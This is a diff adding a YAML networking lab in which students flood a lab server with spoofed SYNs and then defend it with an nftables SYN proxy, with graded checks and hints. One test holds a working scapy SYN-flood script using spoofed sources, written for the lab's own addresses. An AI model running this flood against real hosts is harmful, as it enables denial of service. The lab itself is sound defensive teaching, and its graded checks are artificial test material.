@@ -1,0 +1,59 @@
+title: "SYN floods and the firewall's SYN proxy"
+uid: 01MA3VFV7H1TQRMH8VPTYBT4BB
+duration: 30
+summary: Flood srv1 with spoofed SYNs, watch every one become a half-open entry in fw1's connection table, then let fw1 answer the handshakes itself with SYN cookies (the nftables synproxy statement) so only finished handshakes reach srv1 or the table.
+objectives:
+  - Explain what a SYN flood exhausts, on the server and on a stateful firewall in front of it
+  - Read SYN_SENT and SYN_RECV entries in the conntrack table and count them
+  - Put a SYN proxy in front of one service with notrack, synproxy and tcp_loose off, and say why each piece is needed
+  - Show that a normal client still connects through the proxy, and read the handshake fw1 answers itself
+
+checks:
+  - name: "Task 1: after a SYN flood, fw1 holds almost no half-open entries for srv1"
+    node: fw1
+    via: sh
+    attack: "SYN flood on srv1's HTTP"
+    pause: 2
+    cmd: "n=$(conntrack -L -p tcp --dport 80 -d 192.168.30.10 2>/dev/null | grep -c 198.51.100.); echo \"half-open from the flood: $n\"; [ \"$n\" -lt 50 ] && echo FEW"
+    contains: "FEW"
+    hint: Run SYN flood on srv1's HTTP in Tests, then count fw1's entries with conntrack -L -p tcp --dport 80.
+  - name: "Task 1: fw1's synproxy rule answers the handshakes"
+    node: fw1
+    via: sh
+    attack: "SYN flood on srv1's HTTP"
+    cmd: nft -j list ruleset
+    jq: '[.nftables[] | select(.rule) | .rule | select(any(.expr[]; has("synproxy"))) | .expr[] | select(.counter) | .counter.packets] | (add // 0) > 100'
+    hint: Look for a rule with synproxy in nft list ruleset on fw1, and at its counter.
+  - name: "Baseline: client still fetches srv1's page"
+    baseline: true
+    node: client
+    via: sh
+    cmd: curl -s -m 3 http://192.168.30.10/
+    contains: "hello from srv1"
+    hint: Run client fetches srv1 in Tests.
+
+tests:
+  - name: "SYN flood on srv1's HTTP"
+    node: attacker
+    attack: true
+    cmd: |
+      python3 - <<'PY'
+      import random, time
+      from scapy.all import IP, TCP, conf
+      conf.verb = 0
+      s = conf.L3socket()
+      for i in range(2000):        # 2000 SYNs at about 160 a second (the traffic budget allows 500)
+          s.send(IP(src="198.51.100.%d" % random.randint(2, 254), dst="192.168.30.10") /
+                 TCP(sport=random.randint(1024, 65535), dport=80, flags="S", seq=random.randint(0, 2**32 - 1)))
+          time.sleep(0.005)
+      print("sent 2000 SYNs to srv1:80 from random addresses in 198.51.100.0/24")
+      PY
+    description: 2000 SYNs to srv1's port 80, each from a made-up address in 198.51.100.0/24, at about 160 a second. Nobody will ever answer the SYN-ACKs.
+  - name: "fw1: half-open entries for srv1"
+    node: fw1
+    cmd: "echo \"SYN_SENT/SYN_RECV entries for srv1:80: $(conntrack -L -p tcp --dport 80 -d 192.168.30.10 2>/dev/null | grep -cE 'SYN_(SENT|RECV)')\"; conntrack -C"
+    description: How many half-open connections to srv1:80 fw1 is tracking, and its whole table's size.
+  - name: "client's handshake, as client sees it"
+    node: client
+    cmd: "timeout 4 tcpdump -lni eth1 -c 3 'tcp port 80 and tcp[tcpflags] & tcp-syn != 0' 2>/dev/null & sleep 1; curl -s -m 3 -o /dev/null http://192.168.30.10/; wait"
+    description: The SYN and SYN-ACK of one request to srv1, captured on client. Who wrote the SYN-ACK?
